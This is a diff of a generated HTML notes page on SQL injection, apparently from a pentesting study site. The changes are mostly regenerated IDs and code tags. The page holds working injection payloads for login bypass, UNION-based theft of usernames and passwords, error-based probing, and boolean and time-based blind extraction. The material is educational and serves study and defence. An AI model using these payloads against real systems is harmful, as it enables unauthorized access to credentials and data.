@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:46 -->
+<!-- 2026-12-01 Tue 21:29 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>SQL Injection</title>
@@ -868,24 +868,24 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org10e6372">Impact</a></li>
-<li><a href="#org0a65e90">Identification</a></li>
-<li><a href="#orgd24ab18">Examples</a>
+<li><a href="#orgf2b9e8d">Impact</a></li>
+<li><a href="#orgd49aeac">Identification</a></li>
+<li><a href="#org23023ee">Examples</a>
 <ul>
-<li><a href="#org0f7c40c">Basic — Authentication Bypass</a></li>
-<li><a href="#org05846c2">Union-Based — Extracting Data from Other Tables</a></li>
-<li><a href="#org462b0c4">Error-Based — Extracting Schema via Error Messages</a></li>
-<li><a href="#org4b02e00">Blind SQL Injection — No Visible Output</a>
+<li><a href="#orgc4689e2">Basic — Authentication Bypass</a></li>
+<li><a href="#org4481c95">Union-Based — Extracting Data from Other Tables</a></li>
+<li><a href="#orgeea5991">Error-Based — Extracting Schema via Error Messages</a></li>
+<li><a href="#org932936e">Blind SQL Injection — No Visible Output</a>
 <ul>
-<li><a href="#org802a872">Boolean-Based Blind</a></li>
-<li><a href="#org9b0c21d">Time-Based Blind</a></li>
+<li><a href="#org6ac2c74">Boolean-Based Blind</a></li>
+<li><a href="#org69168cf">Time-Based Blind</a></li>
 </ul>
 </li>
 </ul>
 </li>
-<li><a href="#orgad6c649">Automation with sqlmap</a></li>
-<li><a href="#orgd972de9">Prevention (Defensive)</a></li>
-<li><a href="#orgbcceb49">Tips</a></li>
+<li><a href="#org215492f">Automation with sqlmap</a></li>
+<li><a href="#org789ab91">Prevention (Defensive)</a></li>
+<li><a href="#org9b7f786">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -906,9 +906,9 @@ Related: <a href="20260611T065328--nosql-injection__cybersecurity_pentesting_tec
          <a href="20260611T064753--web-application-testing-methodology__cybersecurity_pentesting_technique.html">Web Application Testing Methodology</a>
          <a href="20260614T002010--pt1-vulnerability-classification-cheat-sheet__comparison_cybersecurity_pentesting_reference.html">PT1 Vulnerability Classification Cheat Sheet</a>
 </p>
-<div id="outline-container-org10e6372" class="outline-2">
-<h2 id="org10e6372">Impact</h2>
-<div class="outline-text-2" id="text-org10e6372">
+<div id="outline-container-orgf2b9e8d" class="outline-2">
+<h2 id="orgf2b9e8d">Impact</h2>
+<div class="outline-text-2" id="text-orgf2b9e8d">
 <ul class="org-ul">
 <li><b>Data Exposure:</b> Unauthorized access to sensitive information</li>
 <li><b>Authentication Bypass:</b> Logging in without valid credentials
@@ -920,30 +920,30 @@ legitimate users from accessing the database</li>
 </ul>
 </div>
 </div>
-<div id="outline-container-org0a65e90" class="outline-2">
-<h2 id="org0a65e90">Identification</h2>
-<div class="outline-text-2" id="text-org0a65e90">
+<div id="outline-container-orgd49aeac" class="outline-2">
+<h2 id="orgd49aeac">Identification</h2>
+<div class="outline-text-2" id="text-orgd49aeac">
 <p>
 Before exploitation — confirm the injection point exists:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_c3998a49f89248cdbda4389dde16e0ff>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_85ca50118e544ddb8204873f572cae06>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff=document.querySelector('button[name=btn_c3998a49f89248cdbda4389dde16e0ff]');
-copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Single quote often breaks the query and errors, confirming injection\nGET /product?id=1'\nGET /product?id=1'' -- comment out the rest\n\n# Boolean-based comparison — behavior should differ between these two\nGET /product?id=1 AND 1=1\nGET /product?id=1 AND 1=2\n`);copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c3998a49f89248cdbda4389dde16e0ff.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_85ca50118e544ddb8204873f572cae06=document.querySelector('button[name=btn_85ca50118e544ddb8204873f572cae06]');
+copyBtnbtn_85ca50118e544ddb8204873f572cae06.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Single quote often breaks the query and errors, confirming injection\nGET /product?id=1'\nGET /product?id=1'' -- comment out the rest\n\n# Boolean-based comparison — behavior should differ between these two\nGET /product?id=1 AND 1=1\nGET /product?id=1 AND 1=2\n`);copyBtnbtn_85ca50118e544ddb8204873f572cae06.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_85ca50118e544ddb8204873f572cae06.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-http"># Single quote often breaks the query and errors, confirming injection
+<pre class="src src-http"><code># Single quote often breaks the query and errors, confirming injection
 GET /product?id=1'
 GET /product?id=1'' -- comment out the rest
 
 # Boolean-based comparison — behavior should differ between these two
 GET /product?id=1 AND 1=1
 GET /product?id=1 AND 1=2
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -953,29 +953,29 @@ parameter is unsanitized and reaches the SQL query directly.
 </p>
 </div>
 </div>
-<div id="outline-container-orgd24ab18" class="outline-2">
-<h2 id="orgd24ab18">Examples</h2>
-<div class="outline-text-2" id="text-orgd24ab18">
+<div id="outline-container-org23023ee" class="outline-2">
+<h2 id="org23023ee">Examples</h2>
+<div class="outline-text-2" id="text-org23023ee">
 </div>
-<div id="outline-container-org0f7c40c" class="outline-3">
-<h3 id="org0f7c40c">Basic — Authentication Bypass</h3>
-<div class="outline-text-3" id="text-org0f7c40c">
+<div id="outline-container-orgc4689e2" class="outline-3">
+<h3 id="orgc4689e2">Basic — Authentication Bypass</h3>
+<div class="outline-text-3" id="text-orgc4689e2">
 <p>
 Consider a login form where a user inputs their username and
 password. The application might construct a SQL query like this:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_651e2610157440cbb1cbfba791f2b93a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_37258b1cde164e5b84ba5d7a26446b42>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_651e2610157440cbb1cbfba791f2b93a=document.querySelector('button[name=btn_651e2610157440cbb1cbfba791f2b93a]');
-copyBtnbtn_651e2610157440cbb1cbfba791f2b93a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT * FROM users WHERE username = '$username' AND password = '$password'\n`);copyBtnbtn_651e2610157440cbb1cbfba791f2b93a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_651e2610157440cbb1cbfba791f2b93a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_37258b1cde164e5b84ba5d7a26446b42=document.querySelector('button[name=btn_37258b1cde164e5b84ba5d7a26446b42]');
+copyBtnbtn_37258b1cde164e5b84ba5d7a26446b42.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT * FROM users WHERE username = '$username' AND password = '$password'\n`);copyBtnbtn_37258b1cde164e5b84ba5d7a26446b42.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_37258b1cde164e5b84ba5d7a26446b42.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-sql"><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> * <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> username = <span style="color: var(--clr-string); background-color: var(--bg-string);">'$username'</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">AND</span> password = <span style="color: var(--clr-string); background-color: var(--bg-string);">'$password'</span>
-</pre>
+<pre class="src src-sql"><code><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> * <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> username = <span style="color: var(--clr-string); background-color: var(--bg-string);">'$username'</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">AND</span> password = <span style="color: var(--clr-string); background-color: var(--bg-string);">'$password'</span>
+</code></pre>
 </div></div>
 
 <p>
@@ -984,16 +984,16 @@ query becomes:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_26bfe3b46abf48709b7c83bb94747d16>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_3e99beb4abbf4b08b2e35d66c35e3725>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16=document.querySelector('button[name=btn_26bfe3b46abf48709b7c83bb94747d16]');
-copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT * FROM users WHERE username = 'admin' OR '1'='1' AND password = '$password'\n`);copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_26bfe3b46abf48709b7c83bb94747d16.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_3e99beb4abbf4b08b2e35d66c35e3725=document.querySelector('button[name=btn_3e99beb4abbf4b08b2e35d66c35e3725]');
+copyBtnbtn_3e99beb4abbf4b08b2e35d66c35e3725.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT * FROM users WHERE username = 'admin' OR '1'='1' AND password = '$password'\n`);copyBtnbtn_3e99beb4abbf4b08b2e35d66c35e3725.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3e99beb4abbf4b08b2e35d66c35e3725.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-sql"><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> * <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> username = <span style="color: var(--clr-string); background-color: var(--bg-string);">'admin'</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">OR</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'1'</span>=<span style="color: var(--clr-string); background-color: var(--bg-string);">'1'</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">AND</span> password = <span style="color: var(--clr-string); background-color: var(--bg-string);">'$password'</span>
-</pre>
+<pre class="src src-sql"><code><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> * <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> username = <span style="color: var(--clr-string); background-color: var(--bg-string);">'admin'</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">OR</span> <span style="color: var(--clr-string); background-color: var(--bg-string);">'1'</span>=<span style="color: var(--clr-string); background-color: var(--bg-string);">'1'</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">AND</span> password = <span style="color: var(--clr-string); background-color: var(--bg-string);">'$password'</span>
+</code></pre>
 </div></div>
 
 <p>
@@ -1004,9 +1004,9 @@ matched rows).
 </p>
 </div>
 </div>
-<div id="outline-container-org05846c2" class="outline-3">
-<h3 id="org05846c2">Union-Based — Extracting Data from Other Tables</h3>
-<div class="outline-text-3" id="text-org05846c2">
+<div id="outline-container-org4481c95" class="outline-3">
+<h3 id="org4481c95">Union-Based — Extracting Data from Other Tables</h3>
+<div class="outline-text-3" id="text-org4481c95">
 <p>
 Used to extract data from other tables by appending a <code>UNION
 SELECT</code> to the original query. Requires the column count and data
@@ -1018,16 +1018,16 @@ If the original query is:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_2d4dee40647648b4b5a9a450dc7490dc>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_9febcbf23b554f07b567be6b62d9502e>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc=document.querySelector('button[name=btn_2d4dee40647648b4b5a9a450dc7490dc]');
-copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = $id\n`);copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_2d4dee40647648b4b5a9a450dc7490dc.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_9febcbf23b554f07b567be6b62d9502e=document.querySelector('button[name=btn_9febcbf23b554f07b567be6b62d9502e]');
+copyBtnbtn_9febcbf23b554f07b567be6b62d9502e.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = $id\n`);copyBtnbtn_9febcbf23b554f07b567be6b62d9502e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_9febcbf23b554f07b567be6b62d9502e.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-sql"><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> product_name, description <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> products <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> id = $id
-</pre>
+<pre class="src src-sql"><code><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> product_name, description <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> products <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> id = $id
+</code></pre>
 </div></div>
 
 <p>
@@ -1035,16 +1035,16 @@ An attacker could inject:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_a0e1ffcf36804c71b538aec997d156b0>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_0a6070173d024251b033dbf29fbf2ddc>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0=document.querySelector('button[name=btn_a0e1ffcf36804c71b538aec997d156b0]');
-copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`1 UNION SELECT username, password FROM users\n`);copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a0e1ffcf36804c71b538aec997d156b0.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_0a6070173d024251b033dbf29fbf2ddc=document.querySelector('button[name=btn_0a6070173d024251b033dbf29fbf2ddc]');
+copyBtnbtn_0a6070173d024251b033dbf29fbf2ddc.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`1 UNION SELECT username, password FROM users\n`);copyBtnbtn_0a6070173d024251b033dbf29fbf2ddc.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0a6070173d024251b033dbf29fbf2ddc.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-sql">1 <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">UNION</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> username, password <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users
-</pre>
+<pre class="src src-sql"><code>1 <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">UNION</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> username, password <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users
+</code></pre>
 </div></div>
 
 <p>
@@ -1052,16 +1052,16 @@ Resulting in:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_f421bccd8dd04fff86e872985da6ee04>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_e140e369e19f435ab919f56c66d92dc4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f421bccd8dd04fff86e872985da6ee04=document.querySelector('button[name=btn_f421bccd8dd04fff86e872985da6ee04]');
-copyBtnbtn_f421bccd8dd04fff86e872985da6ee04.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = 1 UNION SELECT username, password FROM users\n`);copyBtnbtn_f421bccd8dd04fff86e872985da6ee04.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f421bccd8dd04fff86e872985da6ee04.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e140e369e19f435ab919f56c66d92dc4=document.querySelector('button[name=btn_e140e369e19f435ab919f56c66d92dc4]');
+copyBtnbtn_e140e369e19f435ab919f56c66d92dc4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`SELECT product_name, description FROM products WHERE id = 1 UNION SELECT username, password FROM users\n`);copyBtnbtn_e140e369e19f435ab919f56c66d92dc4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e140e369e19f435ab919f56c66d92dc4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-sql"><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> product_name, description <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> products <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> id = 1 <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">UNION</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> username, password <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users
-</pre>
+<pre class="src src-sql"><code><span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> product_name, description <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> products <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">WHERE</span> id = 1 <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">UNION</span> <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">SELECT</span> username, password <span style="color: var(--clr-keyword); background-color: var(--bg-keyword);">FROM</span> users
+</code></pre>
 </div></div>
 
 <p>
@@ -1070,15 +1070,15 @@ same response fields normally used for product name/description.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_12b4892aaad14275ba64109b6ce91521>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_a767dd84b39b4a64be4628968dce159b>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_12b4892aaad14275ba64109b6ce91521=document.querySelector('button[name=btn_12b4892aaad14275ba64109b6ce91521]');
-copyBtnbtn_12b4892aaad14275ba64109b6ce91521.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# First: determine the number of columns via ORDER BY\nGET /product?id=1 ORDER BY 1--\nGET /product?id=1 ORDER BY 2--\nGET /product?id=1 ORDER BY 3--  # error here = 2 columns in original query\n\n# Then: identify which columns reflect in the response\nGET /product?id=-1 UNION SELECT 'a','b'--\n\n# Finally: extract real data into the reflecting columns\nGET /product?id=-1 UNION SELECT username,password FROM users--\n`);copyBtnbtn_12b4892aaad14275ba64109b6ce91521.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_12b4892aaad14275ba64109b6ce91521.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_a767dd84b39b4a64be4628968dce159b=document.querySelector('button[name=btn_a767dd84b39b4a64be4628968dce159b]');
+copyBtnbtn_a767dd84b39b4a64be4628968dce159b.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# First: determine the number of columns via ORDER BY\nGET /product?id=1 ORDER BY 1--\nGET /product?id=1 ORDER BY 2--\nGET /product?id=1 ORDER BY 3--  # error here = 2 columns in original query\n\n# Then: identify which columns reflect in the response\nGET /product?id=-1 UNION SELECT 'a','b'--\n\n# Finally: extract real data into the reflecting columns\nGET /product?id=-1 UNION SELECT username,password FROM users--\n`);copyBtnbtn_a767dd84b39b4a64be4628968dce159b.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a767dd84b39b4a64be4628968dce159b.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-http"># First: determine the number of columns via ORDER BY
+<pre class="src src-http"><code># First: determine the number of columns via ORDER BY
 GET /product?id=1 ORDER BY 1--
 GET /product?id=1 ORDER BY 2--
 GET /product?id=1 ORDER BY 3--  # error here = 2 columns in original query
@@ -1088,29 +1088,29 @@ GET /product?id=-1 UNION SELECT 'a','b'--
 
 # Finally: extract real data into the reflecting columns
 GET /product?id=-1 UNION SELECT username,password FROM users--
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org462b0c4" class="outline-3">
-<h3 id="org462b0c4">Error-Based — Extracting Schema via Error Messages</h3>
-<div class="outline-text-3" id="text-org462b0c4">
+<div id="outline-container-orgeea5991" class="outline-3">
+<h3 id="orgeea5991">Error-Based — Extracting Schema via Error Messages</h3>
+<div class="outline-text-3" id="text-orgeea5991">
 <p>
 Deliberately triggering a malformed query to leak schema
 information through verbose error messages.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_89575cd443294cc3884a5b774371a174>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SQL</span><button class='copyBtn' name=btn_7f7b204335bf4827ad8bd609a9a409d4>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_89575cd443294cc3884a5b774371a174=document.querySelector('button[name=btn_89575cd443294cc3884a5b774371a174]');
-copyBtnbtn_89575cd443294cc3884a5b774371a174.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`' AND (SELECT 0 FROM users WHERE 1=0) --\n`);copyBtnbtn_89575cd443294cc3884a5b774371a174.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_89575cd443294cc3884a5b774371a174.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_7f7b204335bf4827ad8bd609a9a409d4=document.querySelector('button[name=btn_7f7b204335bf4827ad8bd609a9a409d4]');
+copyBtnbtn_7f7b204335bf4827ad8bd609a9a409d4.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`' AND (SELECT 0 FROM users WHERE 1=0) --\n`);copyBtnbtn_7f7b204335bf4827ad8bd609a9a409d4.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7f7b204335bf4827ad8bd609a9a409d4.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-sql"><span style="color: var(--clr-string); background-color: var(--bg-string);">' AND (SELECT 0 FROM users WHERE 1=0) --</span>
-</pre>
+<pre class="src src-sql"><code><span style="color: var(--clr-string); background-color: var(--bg-string);">' AND (SELECT 0 FROM users WHERE 1=0) --</span>
+</code></pre>
 </div></div>
 
 <p>
@@ -1121,27 +1121,27 @@ blind, one confirmed name at a time.
 </p>
 </div>
 </div>
-<div id="outline-container-org4b02e00" class="outline-3">
-<h3 id="org4b02e00">Blind SQL Injection — No Visible Output</h3>
-<div class="outline-text-3" id="text-org4b02e00">
+<div id="outline-container-org932936e" class="outline-3">
+<h3 id="org932936e">Blind SQL Injection — No Visible Output</h3>
+<div class="outline-text-3" id="text-org932936e">
 <p>
 When the application doesn't reflect query results or errors
 directly, infer data one bit/character at a time.
 </p>
 </div>
-<div id="outline-container-org802a872" class="outline-4">
-<h4 id="org802a872">Boolean-Based Blind</h4>
-<div class="outline-text-4" id="text-org802a872">
+<div id="outline-container-org6ac2c74" class="outline-4">
+<h4 id="org6ac2c74">Boolean-Based Blind</h4>
+<div class="outline-text-4" id="text-org6ac2c74">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_a4abea2ac0a74d81a3dbfe38a350dfc8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_ad16c1f13d6d4e01a07cdf5921e5270f>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8=document.querySelector('button[name=btn_a4abea2ac0a74d81a3dbfe38a350dfc8]');
-copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# True condition — page behaves normally\nGET /product?id=1 AND 1=1\n\n# False condition — page behaves differently (missing content, different length)\nGET /product?id=1 AND 1=2\n\n# Extracting data character by character via conditional true/false\nGET /product?id=1 AND SUBSTRING((SELECT username FROM users LIMIT 1),1,1)='a'\n`);copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_a4abea2ac0a74d81a3dbfe38a350dfc8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ad16c1f13d6d4e01a07cdf5921e5270f=document.querySelector('button[name=btn_ad16c1f13d6d4e01a07cdf5921e5270f]');
+copyBtnbtn_ad16c1f13d6d4e01a07cdf5921e5270f.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# True condition — page behaves normally\nGET /product?id=1 AND 1=1\n\n# False condition — page behaves differently (missing content, different length)\nGET /product?id=1 AND 1=2\n\n# Extracting data character by character via conditional true/false\nGET /product?id=1 AND SUBSTRING((SELECT username FROM users LIMIT 1),1,1)='a'\n`);copyBtnbtn_ad16c1f13d6d4e01a07cdf5921e5270f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ad16c1f13d6d4e01a07cdf5921e5270f.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-http"># True condition — page behaves normally
+<pre class="src src-http"><code># True condition — page behaves normally
 GET /product?id=1 AND 1=1
 
 # False condition — page behaves differently (missing content, different length)
@@ -1149,30 +1149,30 @@ GET /product?id=1 AND 1=2
 
 # Extracting data character by character via conditional true/false
 GET /product?id=1 AND SUBSTRING((SELECT username FROM users LIMIT 1),1,1)='a'
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org9b0c21d" class="outline-4">
-<h4 id="org9b0c21d">Time-Based Blind</h4>
-<div class="outline-text-4" id="text-org9b0c21d">
+<div id="outline-container-org69168cf" class="outline-4">
+<h4 id="org69168cf">Time-Based Blind</h4>
+<div class="outline-text-4" id="text-org69168cf">
 <p>
 Used when there's no observable difference in response
 content/behavior at all — infer truth via response delay instead.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_08c369b205184f729bebf5c874e0f3ca>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>HTTP</span><button class='copyBtn' name=btn_480369f766f1494e81c02c33704bb051>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_08c369b205184f729bebf5c874e0f3ca=document.querySelector('button[name=btn_08c369b205184f729bebf5c874e0f3ca]');
-copyBtnbtn_08c369b205184f729bebf5c874e0f3ca.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`GET /product?id=1 AND IF(1=1, SLEEP(5), 0)\nGET /product?id=1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--  -- PostgreSQL\n`);copyBtnbtn_08c369b205184f729bebf5c874e0f3ca.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_08c369b205184f729bebf5c874e0f3ca.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_480369f766f1494e81c02c33704bb051=document.querySelector('button[name=btn_480369f766f1494e81c02c33704bb051]');
+copyBtnbtn_480369f766f1494e81c02c33704bb051.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`GET /product?id=1 AND IF(1=1, SLEEP(5), 0)\nGET /product?id=1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--  -- PostgreSQL\n`);copyBtnbtn_480369f766f1494e81c02c33704bb051.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_480369f766f1494e81c02c33704bb051.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-http">GET /product?id=1 AND IF(1=1, SLEEP(5), 0)
+<pre class="src src-http"><code>GET /product?id=1 AND IF(1=1, SLEEP(5), 0)
 GET /product?id=1; SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END--  -- PostgreSQL
-</pre>
+</code></pre>
 </div></div>
 
 <p>
